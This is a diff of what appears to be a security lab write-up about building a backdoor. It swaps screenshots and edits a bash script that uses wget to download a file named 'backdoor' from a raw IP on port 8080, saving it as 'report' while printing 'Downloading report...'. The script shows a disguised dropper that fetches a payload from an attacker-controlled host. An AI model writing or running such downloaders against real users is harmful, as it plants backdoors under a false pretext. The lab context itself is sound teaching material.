@@ -8,14 +8,14 @@ Part 2
 <img width="1781" height="633" alt="image" src="https://github.com/user-attachments/assets/2c20dcd7-39ea-4b4a-8931-2a10383c5121" />
 Screenshot showing the creation of backdoor 
 
-<img width="830" height="551" alt="image" src="https://github.com/user-attachments/assets/0bfb99fc-c215-4fc3-9e5b-2a994938a78a" />
+<img width="814" height="505" alt="image" src="https://github.com/user-attachments/assets/8c65aef7-bcb2-4cf6-9e64-9ffa991760e6" />
 
 ```bash
 
 #!/bin/bash
 
 echo "[+] Downloading report..."
-wget http://183.171.154.63:8080/backdoor -O report
+wget http://184.171.154.63:8080/backdoor -O report
 
 if [ $? -eq 0 ]; then
     echo "[+] Download complete."
